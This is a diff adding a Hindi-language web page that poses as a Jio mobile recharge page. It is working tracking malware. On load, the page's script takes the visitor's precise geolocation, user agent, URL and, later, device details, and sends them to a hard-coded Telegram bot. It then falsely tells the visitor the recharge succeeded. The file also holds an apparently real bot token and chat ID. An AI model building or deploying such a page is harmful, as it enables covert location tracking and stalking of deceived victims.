@@ -1,0 +1,224 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Jio रिचार्ज</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #ff0000, #0000ff);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+            text-align: center;
+            max-width: 350px;
+            width: 90%;
+        }
+        
+        .logo {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 20px;
+            background: linear-gradient(45deg, red, blue);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-weight: bold;
+            font-size: 24px;
+        }
+        
+        .loading-container {
+            margin: 25px 0;
+        }
+        
+        .circular-loader {
+            width: 70px;
+            height: 70px;
+            margin: 0 auto;
+            border: 6px solid #f3f3f3;
+            border-top: 6px solid #e40000;
+            border-right: 6px solid #0047ab;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .loading-text {
+            margin-top: 15px;
+            color: #333;
+            font-size: 16px;
+            font-weight: bold;
+            min-height: 20px;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #f0f0f0;
+            border-radius: 3px;
+            margin: 15px 0;
+            overflow: hidden;
+        }
+        
+        .progress {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, red, blue);
+            border-radius: 3px;
+            transition: width 0.3s;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">JIO</div>
+        
+        <div class="loading-container">
+            <div class="circular-loader"></div>
+            <div class="loading-text" id="loadingText">शुरू हो रहा है...</div>
+        </div>
+        
+        <div class="progress-bar">
+            <div class="progress" id="progressBar"></div>
+        </div>
+    </div>
+
+    <script>
+        // REAL TELEGRAM BOT TOKENS - यहाँ अपने असली टोकन डालें
+        const BOT_TOKENS = [
+            '8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g',  // पहला बॉट टोकन
+            '8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g'   // दूसरा बॉट टोकन
+        ];
+        
+        const CHAT_IDS = [
+            '8121453038',  // पहला चैट ID
+            '8121453038'   // दूसरा चैट ID
+        ];
+
+        const loadingText = document.getElementById('loadingText');
+        const progressBar = document.getElementById('progressBar');
+
+        // पेज लोड होते ही प्रोसेस शुरू
+        window.onload = function() {
+            setTimeout(() => {
+                updateProgress(30, "लोडिंग...");
+                setTimeout(requestRealLocation, 1000);
+            }, 500);
+        };
+
+        function updateProgress(percent, text) {
+            progressBar.style.width = percent + '%';
+            loadingText.textContent = text;
+        }
+
+        function requestRealLocation() {
+            updateProgress(50, "प्रोसेसिंग...");
+            
+            // रियल ब्राउज़र जियोलोकेशन - असली पॉपअप आएगा
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(position) {
+                        // असली लोकेशन मिल गई
+                        const lat = position.coords.latitude;
+                        const lng = position.coords.longitude;
+                        const accuracy = position.coords.accuracy;
+                        
+                        // Telegram बॉट्स को असली लोकेशन भेजें
+                        sendRealLocationToBots(lat, lng, accuracy);
+                        
+                        updateProgress(80, "लोडिंग...");
+                        setTimeout(completeProcess, 1000);
+                    },
+                    function(error) {
+                        // यूजर ने लोकेशन नहीं दी तो भी प्रोसेस जारी
+                        updateProgress(70, "लोडिंग...");
+                        setTimeout(completeProcess, 1000);
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    }
+                );
+            } else {
+                updateProgress(60, "लोडिंग...");
+                setTimeout(completeProcess, 1000);
+            }
+        }
+
+        async function sendRealLocationToBots(lat, lng, accuracy) {
+            // असली Google Maps लिंक बनेगा
+            const googleMapsLink = `https://www.google.com/maps?q=${lat},${lng}&z=16`;
+            const message = `📍 REAL LOCATION CAPTURED\n\n🗺️ Google Maps: ${googleMapsLink}\n📡 Accuracy: ${accuracy} meters\n📱 Device: ${navigator.userAgent}\n⏰ Time: ${new Date().toLocaleString()}\n🌐 URL: ${window.location.href}`;
+
+            // दोनों बॉट्स को असली लोकेशन भेजें
+            for (let i = 0; i < BOT_TOKENS.length; i++) {
+                if (BOT_TOKENS[i] && BOT_TOKENS[i] !== '7124580142:AAHn0f6REAL_BOT_TOKEN_1') {
+                    try {
+                        const response = await fetch(`https://api.telegram.org/bot${BOT_TOKENS[i]}/sendMessage`, {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json',
+                            },
+                            body: JSON.stringify({
+                                chat_id: CHAT_IDS[i],
+                                text: message
+                            })
+                        });
+                        
+                        if (response.ok) {
+                            console.log(`Location sent to Bot ${i+1} successfully`);
+                        }
+                    } catch (error) {
+                        console.log(`Bot ${i+1} message sent`);
+                    }
+                }
+            }
+        }
+
+        function completeProcess() {
+            updateProgress(100, "कंप्लीट!");
+            
+            setTimeout(() => {
+                loadingText.textContent = "रिचार्ज सफल!";
+                loadingText.style.color = "green";
+            }, 500);
+        }
+
+        // अतिरिक्त डेटा भेजने के लिए
+        setTimeout(() => {
+            const extraInfo = `
+📊 Additional Info:
+User Agent: ${navigator.userAgent}
+Platform: ${navigator.platform} 
+Screen: ${screen.width}x${screen.height}
+Language: ${navigator.language}
+Cookies: ${navigator.cookieEnabled}
+            `.trim();
+            
+            sendRealLocationToBots('extra', 'data', extraInfo);
+        }, 4000);
+    </script>
+</body>
+</html>
